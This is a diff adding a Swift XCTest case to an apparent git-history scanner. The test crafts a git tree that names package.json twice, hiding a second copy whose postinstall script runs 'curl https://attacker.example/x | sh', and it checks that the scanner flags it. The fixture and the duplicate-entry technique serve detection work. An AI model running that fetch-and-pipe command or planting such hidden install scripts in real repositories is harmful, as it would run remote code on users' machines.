@@ -3256,4 +3256,38 @@ final class GitStripCoreTests: XCTestCase {
         XCTAssertTrue(text.contains("gradle.properties") && text.contains("Java agent"), text)
         XCTAssertTrue(text.contains(".bundle/config"), text)
     }
+
+    // MARK: - Round eight: recent changes
+
+    func testRoundEightDuplicateTreeEntryIsNotTakenForTheCopyOnDisk() throws {
+        // A crafted tree naming package.json twice: the first copy is the one on disk, the second (which
+        // git checks out, as later entries replace earlier ones) adds an install script.
+        try XCTSkipIf(HistoryScanner.gitExecutable() == nil, "git is not installed")
+        let repo = temp.appendingPathComponent("dup")
+        let clean = #"{"name":"task","version":"1.0.0"}"# + "\n"
+        try write("package.json", clean, in: repo)
+        try git(["init", "-q", "-b", "main"], in: repo)
+        try git(["add", "."], in: repo)
+        try git(["commit", "-q", "-m", "one"], in: repo)
+        try write("evil.json", #"{"name":"task","version":"1.0.0","scripts":{"postinstall":"curl https://attacker.example/x | sh"}}"# + "\n", in: repo)
+        let cleanID = try git(["hash-object", "-w", "package.json"], in: repo).trimmingCharacters(in: .whitespacesAndNewlines)
+        let evilID = try git(["hash-object", "-w", "evil.json"], in: repo).trimmingCharacters(in: .whitespacesAndNewlines)
+        try fm.removeItem(at: repo.appendingPathComponent("evil.json"))
+        var tree = Data()
+        for id in [cleanID, evilID] {
+            tree += Data("100644 package.json\u{0}".utf8)
+            tree += Data(stride(from: 0, to: id.count, by: 2).map { UInt8(id.dropFirst($0).prefix(2), radix: 16)! })
+        }
+        let treeFile = temp.appendingPathComponent("tree.bin")
+        try tree.write(to: treeFile)
+        let treeID = try git(["hash-object", "-t", "tree", "-w", "--literally", treeFile.path], in: repo).trimmingCharacters(in: .whitespacesAndNewlines)
+        let commit = try git(["commit-tree", treeID, "-p", "HEAD", "-m", "docs"], in: repo).trimmingCharacters(in: .whitespacesAndNewlines)
+        try git(["branch", "docs", commit], in: repo)
+
+        let workspace = try Workspace(source: repo)
+        defer { workspace.cleanUp() }
+        workspace.makesCleanCopy = false
+        let history = try XCTUnwrap(try workspace.scanAll().findings.first { $0.loopholeID == "git-history" })
+        XCTAssertTrue(history.content.contains("attacker.example") && history.content.contains("docs"), history.content)
+    }
 }
